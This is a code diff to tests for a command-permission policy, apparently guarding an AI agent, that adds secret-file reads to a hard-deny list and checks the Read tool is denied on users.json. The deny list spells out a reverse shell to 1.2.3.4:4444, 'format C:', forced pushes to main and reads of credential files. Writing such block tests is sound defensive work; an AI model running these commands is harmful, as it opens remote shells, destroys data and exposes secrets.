@@ -30,6 +30,8 @@ test("policy: hard denies cannot be bypassed, even in full mode or by user rules
     "git push --force origin main",
     "git push origin main -f",
     "cat ~/.vesyra/devices.json",
+    "cat ~/.vesyra/users.json",
+    "type C:\\Users\\me\\.vesyra\\admin.secret",
     "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
     "format C:",
   ];
@@ -44,6 +46,7 @@ test("policy: hard denies cannot be bypassed, even in full mode or by user rules
 
 test("policy: vesyra's own secrets are off limits to file tools", () => {
   assert.equal(decide({ tool: "Read", input: { file_path: "/home/me/.vesyra/devices.json" }, cwd, mode: "full" }).decision, "deny");
+  assert.equal(decide({ tool: "Read", input: { file_path: "/home/me/.vesyra/users.json" }, cwd, mode: "full" }).decision, "deny");
 });
 
 test("policy: risky commands ask, safe read-only commands pass", () => {
